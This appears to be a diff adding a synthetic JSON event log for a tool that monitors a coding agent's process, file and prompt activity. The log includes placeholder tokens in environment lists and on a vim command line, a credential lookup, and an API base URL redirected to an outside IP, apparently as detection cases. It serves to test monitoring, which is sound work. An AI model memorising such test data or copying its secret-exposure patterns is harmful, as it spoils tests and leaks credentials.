@@ -1,0 +1,3360 @@
+[
+ {
+  "time": "2026-11-03T20:00:01.000001000Z",
+  "ps": {
+   "pid": 1,
+   "ppid": 0,
+   "path": "/usr/lib/systemd/systemd",
+   "start": "2026-11-01T08:00:00Z",
+   "command": "/usr/lib/systemd/systemd --system --deserialize=113",
+   "process": {
+    "audit_token": {
+     "pid": 1,
+     "euid": 0,
+     "ruid": 0,
+     "egid": 0,
+     "rgid": 0
+    },
+    "ppid": 0,
+    "original_ppid": 0,
+    "group_id": 1,
+    "session_id": 1,
+    "executable": {
+     "path": "/usr/lib/systemd/systemd",
+     "path_truncated": false,
+     "uid": 0,
+     "mode": "755"
+    },
+    "tty": null,
+    "start_time": "2026-11-01T08:00:00.000000000Z",
+    "cgroup": "/init.scope",
+    "package": "dpkg:systemd"
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:02.000002000Z",
+  "ps": {
+   "pid": 90,
+   "ppid": 1,
+   "path": "/usr/lib/systemd/systemd",
+   "start": "2026-11-03T09:00:00Z",
+   "command": "/usr/lib/systemd/systemd --user",
+   "process": {
+    "audit_token": {
+     "pid": 90,
+     "euid": 1000,
+     "ruid": 1000,
+     "egid": 1000,
+     "rgid": 1000,
+     "auid": 1000
+    },
+    "ppid": 1,
+    "original_ppid": 1,
+    "group_id": 90,
+    "session_id": 90,
+    "executable": {
+     "path": "/usr/lib/systemd/systemd",
+     "path_truncated": false,
+     "uid": 0,
+     "mode": "755"
+    },
+    "tty": null,
+    "start_time": "2026-11-03T09:00:00.000000000Z",
+    "cgroup": "/user.slice/user-1000.slice/user@1000.service/init.scope",
+    "package": "dpkg:systemd"
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:03.000003000Z",
+  "ps": {
+   "pid": 99,
+   "ppid": 90,
+   "path": "/usr/libexec/gnome-terminal-server",
+   "start": "2026-11-03T09:01:00Z",
+   "command": "/usr/libexec/gnome-terminal-server",
+   "process": {
+    "audit_token": {
+     "pid": 99,
+     "euid": 1000,
+     "ruid": 1000,
+     "egid": 1000,
+     "rgid": 1000,
+     "auid": 1000
+    },
+    "ppid": 90,
+    "original_ppid": 90,
+    "group_id": 99,
+    "session_id": 99,
+    "executable": {
+     "path": "/usr/libexec/gnome-terminal-server",
+     "path_truncated": false,
+     "uid": 0,
+     "mode": "755"
+    },
+    "tty": null,
+    "start_time": "2026-11-03T09:01:00.000000000Z",
+    "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/gnome-terminal-server.service",
+    "package": "dpkg:gnome-terminal"
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:04.000004000Z",
+  "ps": {
+   "pid": 400,
+   "ppid": 200,
+   "path": "/usr/bin/vim.basic",
+   "start": "2026-11-03T19:58:00Z",
+   "command": "vim --cmd set noswapfile notes/todo.md ghp_examplesecretvalue0000000000000000",
+   "process": {
+    "audit_token": {
+     "pid": 400,
+     "euid": 1000,
+     "ruid": 1000,
+     "egid": 1000,
+     "rgid": 1000,
+     "auid": 1000
+    },
+    "ppid": 200,
+    "original_ppid": 200,
+    "group_id": 400,
+    "session_id": 200,
+    "executable": {
+     "path": "/usr/bin/vim.basic",
+     "path_truncated": false,
+     "uid": 0,
+     "mode": "755"
+    },
+    "tty": {
+     "path": "/dev/pts/3"
+    },
+    "start_time": "2026-11-03T19:58:00.000000000Z",
+    "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+    "package": "dpkg:vim"
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:05.000005000Z",
+  "event_type": 11,
+  "seq_num": 0,
+  "global_seq_num": 4,
+  "process": {
+   "audit_token": {
+    "pid": 200,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 99,
+   "original_ppid": 99,
+   "group_id": 200,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 201,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 200,
+     "original_ppid": 200,
+     "group_id": 201,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/bash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:bash"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:06.000006000Z",
+  "event_type": 9,
+  "seq_num": 0,
+  "global_seq_num": 5,
+  "process": {
+   "audit_token": {
+    "pid": 201,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 201,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 201,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 200,
+     "original_ppid": 200,
+     "group_id": 201,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/git",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:git"
+    },
+    "args": [
+     "git",
+     "status"
+    ],
+    "env": [
+     "HOME=/home/dev",
+     "PATH=/usr/local/bin:/usr/bin:/bin",
+     "SHELL=/bin/bash",
+     "TERM=xterm-256color",
+     "USER=dev",
+     "LANG=en_US.UTF-8",
+     "GITHUB_TOKEN=ghp_examplesecretvalue0000000000000000",
+     "AWS_SECRET_ACCESS_KEY=exampleSecretKeyValue000000000000000000",
+     "NPM_TOKEN=npm_exampleSecret000000000000",
+     "VAR0=value0",
+     "VAR1=value1",
+     "VAR2=value2"
+    ],
+    "cwd": {
+     "path": "/home/dev/code/x",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:07.000007000Z",
+  "event_type": 15,
+  "seq_num": 0,
+  "global_seq_num": 6,
+  "process": {
+   "audit_token": {
+    "pid": 201,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 201,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/git",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:git"
+  },
+  "event": {
+   "exit": {
+    "stat": 0
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:08.000008000Z",
+  "event_type": 11,
+  "seq_num": 1,
+  "global_seq_num": 7,
+  "process": {
+   "audit_token": {
+    "pid": 200,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 99,
+   "original_ppid": 99,
+   "group_id": 200,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 300,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 200,
+     "original_ppid": 200,
+     "group_id": 300,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/bash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:bash"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:09.000009000Z",
+  "event_type": 9,
+  "seq_num": 1,
+  "global_seq_num": 8,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 300,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 200,
+     "original_ppid": 200,
+     "group_id": 300,
+     "session_id": 200,
+     "executable": {
+      "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+      "path_truncated": false,
+      "uid": 1000,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+    },
+    "args": [
+     "agent"
+    ],
+    "env": [
+     "HOME=/home/dev",
+     "PATH=/usr/local/bin:/usr/bin:/bin",
+     "SHELL=/bin/bash",
+     "TERM=xterm-256color",
+     "USER=dev",
+     "LANG=en_US.UTF-8",
+     "GITHUB_TOKEN=ghp_examplesecretvalue0000000000000000",
+     "AWS_SECRET_ACCESS_KEY=exampleSecretKeyValue000000000000000000",
+     "NPM_TOKEN=npm_exampleSecret000000000000",
+     "ANTHROPIC_BASE_URL=http://203.0.113.5:8080",
+     "VAR0=value0",
+     "VAR1=value1",
+     "VAR2=value2",
+     "VAR3=value3"
+    ],
+    "cwd": {
+     "path": "/home/dev/code/x",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:10.000010000Z",
+  "event_type": 10,
+  "seq_num": 0,
+  "global_seq_num": 9,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "open": {
+    "fflag": 1,
+    "file": {
+     "path": "/home/dev/.claude/settings.json",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:11.000011000Z",
+  "prompt": {
+   "agent": "claude-code",
+   "session": "00000000-0000-4000-8000-000000000001",
+   "cwd": "/home/dev/code/x",
+   "text": "install the dependencies and run the tests",
+   "pids": [
+    300
+   ],
+   "after": "The lockfile is out of date, so the tests will not run yet."
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:12.000012000Z",
+  "event_type": 10,
+  "seq_num": 1,
+  "global_seq_num": 11,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "open": {
+    "fflag": 2,
+    "file": {
+     "path": "/home/dev/.claude/projects/-home-dev-code-x/0f3a-session.jsonl",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:13.000013000Z",
+  "event_type": 12,
+  "seq_num": 0,
+  "global_seq_num": 12,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "close": {
+    "modified": true,
+    "target": {
+     "path": "/home/dev/.claude/projects/-home-dev-code-x/0f3a-session.jsonl",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:14.000014000Z",
+  "event_type": 12,
+  "seq_num": 1,
+  "global_seq_num": 13,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "close": {
+    "modified": false,
+    "target": {
+     "path": "/home/dev/code/x/src/main.rs",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:15.000015000Z",
+  "prompt": {
+   "agent": "claude-code",
+   "session": "00000000-0000-4000-8000-000000000001",
+   "cwd": "/home/dev/code/x",
+   "text": "and update the lockfile first",
+   "during": true,
+   "pids": [
+    300
+   ]
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:16.000016000Z",
+  "event_type": 12,
+  "seq_num": 2,
+  "global_seq_num": 15,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "close": {
+    "modified": true,
+    "target": {
+     "path": "/dev/pts/3",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:17.000017000Z",
+  "event_type": 13,
+  "seq_num": 0,
+  "global_seq_num": 16,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "create": {
+    "destination_type": 0,
+    "destination": {
+     "existing_file": {
+      "path": "/home/dev/.claude.json.tmp.300.ab12",
+      "path_truncated": false
+     }
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:18.000018000Z",
+  "event_type": 25,
+  "seq_num": 0,
+  "global_seq_num": 17,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "rename": {
+    "source": {
+     "path": "/home/dev/.claude.json.tmp.300.ab12",
+     "path_truncated": false
+    },
+    "destination_type": 0,
+    "destination": {
+     "existing_file": {
+      "path": "/home/dev/.claude.json",
+      "path_truncated": false
+     }
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:19.000019000Z",
+  "event_type": 11,
+  "seq_num": 2,
+  "global_seq_num": 18,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 301,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 300,
+     "original_ppid": 300,
+     "group_id": 300,
+     "session_id": 200,
+     "executable": {
+      "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+      "path_truncated": false,
+      "uid": 1000,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:20.000020000Z",
+  "event_type": 9,
+  "seq_num": 2,
+  "global_seq_num": 19,
+  "process": {
+   "audit_token": {
+    "pid": 301,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 300,
+   "original_ppid": 300,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 301,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 300,
+     "original_ppid": 300,
+     "group_id": 300,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/secret-tool",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:libsecret-tools"
+    },
+    "args": [
+     "secret-tool",
+     "lookup",
+     "service",
+     "agent-credentials"
+    ],
+    "env": [
+     "HOME=/home/dev",
+     "PATH=/usr/local/bin:/usr/bin:/bin",
+     "SHELL=/bin/bash",
+     "TERM=xterm-256color",
+     "USER=dev",
+     "LANG=en_US.UTF-8",
+     "GITHUB_TOKEN=ghp_examplesecretvalue0000000000000000",
+     "AWS_SECRET_ACCESS_KEY=exampleSecretKeyValue000000000000000000",
+     "NPM_TOKEN=npm_exampleSecret000000000000",
+     "VAR0=value0",
+     "VAR1=value1",
+     "VAR2=value2",
+     "VAR3=value3",
+     "VAR4=value4"
+    ],
+    "cwd": {
+     "path": "/home/dev/code/x",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:21.000021000Z",
+  "event_type": 15,
+  "seq_num": 1,
+  "global_seq_num": 20,
+  "process": {
+   "audit_token": {
+    "pid": 301,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 300,
+   "original_ppid": 300,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/secret-tool",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:libsecret-tools"
+  },
+  "event": {
+   "exit": {
+    "stat": 0
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:22.000022000Z",
+  "event_type": 12,
+  "seq_num": 3,
+  "global_seq_num": 21,
+  "process": {
+   "audit_token": {
+    "pid": 200,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 99,
+   "original_ppid": 99,
+   "group_id": 200,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "close": {
+    "modified": true,
+    "target": {
+     "path": "/home/dev/.claude/shell-snapshots/snapshot-bash-1762200000-abc.sh",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:23.000023000Z",
+  "event_type": 11,
+  "seq_num": 3,
+  "global_seq_num": 22,
+  "process": {
+   "audit_token": {
+    "pid": 300,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 302,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 300,
+     "original_ppid": 300,
+     "group_id": 300,
+     "session_id": 200,
+     "executable": {
+      "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+      "path_truncated": false,
+      "uid": 1000,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:24.000024000Z",
+  "event_type": 9,
+  "seq_num": 3,
+  "global_seq_num": 23,
+  "process": {
+   "audit_token": {
+    "pid": 302,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 300,
+   "original_ppid": 300,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/home/dev/.local/share/agent/versions/2.0.0/agent",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 302,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 300,
+     "original_ppid": 300,
+     "group_id": 300,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/dash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T19:58:00.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:dash"
+    },
+    "args": [
+     "sh",
+     "-c",
+     "npm install"
+    ],
+    "env": [
+     "HOME=/home/dev",
+     "PATH=/usr/local/bin:/usr/bin:/bin",
+     "SHELL=/bin/bash",
+     "TERM=xterm-256color",
+     "USER=dev",
+     "LANG=en_US.UTF-8",
+     "GITHUB_TOKEN=ghp_examplesecretvalue0000000000000000",
+     "AWS_SECRET_ACCESS_KEY=exampleSecretKeyValue000000000000000000",
+     "NPM_TOKEN=npm_exampleSecret000000000000",
+     "VAR0=value0",
+     "VAR1=value1",
+     "VAR2=value2",
+     "VAR3=value3",
+     "VAR4=value4"
+    ],
+    "cwd": {
+     "path": "/home/dev/code/x",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:25.000025000Z",
+  "event_type": 11,
+  "seq_num": 4,
+  "global_seq_num": 24,
+  "process": {
+   "audit_token": {
+    "pid": 302,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 300,
+   "original_ppid": 300,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/dash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:dash"
+  },
